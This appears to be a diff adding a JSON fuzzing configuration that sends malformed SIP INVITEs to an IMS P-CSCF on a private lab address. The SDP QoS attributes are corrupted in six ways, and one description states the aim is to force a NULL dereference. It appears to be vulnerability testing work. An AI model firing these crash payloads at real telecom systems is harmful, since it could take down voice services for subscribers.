@@ -1,0 +1,117 @@
+{
+  "defaults": {
+    "type": "INVITE",
+    "transport": "UDP",
+    "dst_ip": "172.22.0.21",
+    "dst_port": 5060,
+    "iterations": 1,
+    "delay_ms": 0,
+    "base_params": {
+      "domain": "ims.mnc001.mcc001.3gppnetwork.org",
+      "from_user": "111111",
+      "msisdn": "222222",
+      "pcscf_host": "172.22.0.21",
+      "pcscf_port": 5060,
+      "contact_host": "172.22.0.21",
+      "contact_port": 5060
+    }
+  },
+  "sequence": [
+    {
+      "name": "Garbage QoS tokens",
+      "description": "Inject garbage/Unicode tokens into a=des/curr/conf attributes.",
+      "iterations": 50,
+      "delay_ms": 100,
+      "fuzz_fields": {
+        "headers": {
+          "X-Probe-Id": "msv4629-garbage-qos"
+        },
+        "sdp": [
+          "v=0\r\no=111111 2001 2001 IN IP4 172.22.0.21\r\ns=MSV4629 Garbage Tokens\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nm=audio 49200 RTP/AVP 0\r\na=rtpmap:0 PCMU/8000\r\na=des: & Bg %GAm\r\na=curr:qos local sendrecv\r\na=conf:qos remote none\r\n",
+          "v=0\r\no=111111 2001 2001 IN IP4 172.22.0.21\r\ns=MSV4629 Garbage Tokens\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nm=audio 49200 RTP/AVP 0\r\na=rtpmap:0 PCMU/8000\r\na=des:!!!@@@@@####\r\na=curr:qos local sendrecv\r\na=conf:qos remote none\r\n",
+          "v=0\r\no=111111 2001 2001 IN IP4 172.22.0.21\r\ns=MSV4629 Garbage Tokens\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nm=audio 49200 RTP/AVP 0\r\na=rtpmap:0 PCMU/8000\r\na=des:qos \u0001\u0002\u007f\r\na=curr:qos local sendrecv\r\na=conf:qos remote none\r\n"
+        ]
+      }
+    },
+    {
+      "name": "Truncated curr attributes",
+      "description": "Drop required tokens from a=curr to force NULL deref.",
+      "iterations": 60,
+      "delay_ms": 80,
+      "fuzz_fields": {
+        "headers": {
+          "X-Probe-Id": "msv4629-truncated-curr"
+        },
+        "sdp": [
+          "v=0\r\no=111111 2002 2002 IN IP4 172.22.0.21\r\ns=MSV4629 Truncated Tokens\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nm=audio 49202 RTP/AVP 0\r\na=rtpmap:0 PCMU/8000\r\na=curr:qos\r\na=des:qos local none\r\na=conf:qos remote none\r\n",
+          "v=0\r\no=111111 2002 2002 IN IP4 172.22.0.21\r\ns=MSV4629 Truncated Tokens\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nm=audio 49202 RTP/AVP 0\r\na=rtpmap:0 PCMU/8000\r\na=curr:qos local\r\na=des:qos local none\r\na=conf:qos remote none\r\n",
+          "v=0\r\no=111111 2002 2002 IN IP4 172.22.0.21\r\ns=MSV4629 Truncated Tokens\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nm=audio 49202 RTP/AVP 0\r\na=rtpmap:0 PCMU/8000\r\na=curr:\r\na=des:qos local none\r\na=conf:qos remote none\r\n"
+        ]
+      }
+    },
+    {
+      "name": "Overlong conf attributes",
+      "description": "Overflow token count in a=conf to stretch parsing arrays.",
+      "iterations": 60,
+      "delay_ms": 80,
+      "fuzz_fields": {
+        "headers": {
+          "X-Probe-Id": "msv4629-overlong-conf"
+        },
+        "sdp": [
+          "v=0\r\no=111111 2003 2003 IN IP4 172.22.0.21\r\ns=MSV4629 Overlong Tokens\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nm=audio 49204 RTP/AVP 0\r\na=rtpmap:0 PCMU/8000\r\na=curr:qos local sendrecv\r\na=des:qos local none\r\na=conf:x a b c d e f g h i j k l m n o p q r s\r\n",
+          "v=0\r\no=111111 2003 2003 IN IP4 172.22.0.21\r\ns=MSV4629 Overlong Tokens\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nm=audio 49204 RTP/AVP 0\r\na=rtpmap:0 PCMU/8000\r\na=curr:qos local sendrecv\r\na=des:qos local none\r\na=conf:qos remote none none none none\r\n",
+          "v=0\r\no=111111 2003 2003 IN IP4 172.22.0.21\r\ns=MSV4629 Overlong Tokens\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nm=audio 49204 RTP/AVP 0\r\na=rtpmap:0 PCMU/8000\r\na=curr:qos local sendrecv\r\na=des:qos local none\r\na=conf:qos remote none12345678901234567890\r\n"
+        ]
+      }
+    },
+    {
+      "name": "Colon-less QoS attributes",
+      "description": "Remove or move the colon separator inside QoS attributes.",
+      "iterations": 70,
+      "delay_ms": 60,
+      "fuzz_fields": {
+        "headers": {
+          "X-Probe-Id": "msv4629-no-colon"
+        },
+        "sdp": [
+          "v=0\r\no=111111 2004 2004 IN IP4 172.22.0.21\r\ns=MSV4629 No Colon\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nm=audio 49206 RTP/AVP 0\r\na=rtpmap:0 PCMU/8000\r\na=des q0s local sendrecv\r\na=curr:qos local sendrecv\r\na=conf:qos remote none\r\n",
+          "v=0\r\no=111111 2004 2004 IN IP4 172.22.0.21\r\ns=MSV4629 No Colon\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nm=audio 49206 RTP/AVP 0\r\na=rtpmap:0 PCMU/8000\r\na=curr qos local sendrecv\r\na=des:qos local none\r\na=conf:qos remote none\r\n",
+          "v=0\r\no=111111 2004 2004 IN IP4 172.22.0.21\r\ns=MSV4629 No Colon\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nm=audio 49206 RTP/AVP 0\r\na=rtpmap:0 PCMU/8000\r\na=conf qos remote none\r\na=curr:qos local sendrecv\r\na=des:qos local none\r\n"
+        ]
+      }
+    },
+    {
+      "name": "Shuffled attribute names",
+      "description": "Swap curr/des/conf ordering and add malformed prefixes.",
+      "iterations": 80,
+      "delay_ms": 50,
+      "fuzz_fields": {
+        "headers": {
+          "X-Probe-Id": "msv4629-shuffled-attr"
+        },
+        "sdp": [
+          "v=0\r\no=111111 2005 2005 IN IP4 172.22.0.21\r\ns=MSV4629 Shuffled Attributes\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nm=audio 49208 RTP/AVP 0\r\na=rtpmap:0 PCMU/8000\r\na=qos:des local local local\r\na=curr:qos local sendrecv\r\na=conf:qos remote none\r\n",
+          "v=0\r\no=111111 2005 2005 IN IP4 172.22.0.21\r\ns=MSV4629 Shuffled Attributes\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nm=audio 49208 RTP/AVP 0\r\na=rtpmap:0 PCMU/8000\r\na=curr::qos local sendrecv\r\na=conf:qos remote none\r\na=des:qos local none\r\n",
+          "v=0\r\no=111111 2005 2005 IN IP4 172.22.0.21\r\ns=MSV4629 Shuffled Attributes\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nm=audio 49208 RTP/AVP 0\r\na=rtpmap:0 PCMU/8000\r\na=des:curr:conf local sendrecv\r\na=curr:qos remote none none\r\na=conf:curr local sendrecv\r\n"
+        ]
+      }
+    },
+    {
+      "name": "Unicode QoS flood",
+      "description": "Fill QoS attributes with unicode/emoji payloads.",
+      "iterations": 90,
+      "delay_ms": 40,
+      "fuzz_fields": {
+        "headers": {
+          "X-Probe-Id": "msv4629-unicode-flood"
+        },
+        "sdp": [
+          "v=0\r\no=111111 2006 2006 IN IP4 172.22.0.21\r\ns=MSV4629 Unicode Flood\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nm=audio 49210 RTP/AVP 0\r\na=rtpmap:0 PCMU/8000\r\na=curr:qos local sendrecv\r\na=des:qos local none\r\na=conf:\u263a\u263b\u2665\u2666\u2663\r\n",
+          "v=0\r\no=111111 2006 2006 IN IP4 172.22.0.21\r\ns=MSV4629 Unicode Flood\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nm=audio 49210 RTP/AVP 0\r\na=rtpmap:0 PCMU/8000\r\na=curr:qos \u0001\u0002\u0003\u007f local\r\na=des:qos local none\r\na=conf:qos remote none\r\n",
+          "v=0\r\no=111111 2006 2006 IN IP4 172.22.0.21\r\ns=MSV4629 Unicode Flood\r\nc=IN IP4 172.22.0.21\r\nt=0 0\r\nm=audio 49210 RTP/AVP 0\r\na=rtpmap:0 PCMU/8000\r\na=des:qos local \u200b\u200c\u200d none\r\na=curr:qos local sendrecv\r\na=conf:qos remote \ufeff\ufeff\r\n"
+        ]
+      }
+    }
+  ]
+}
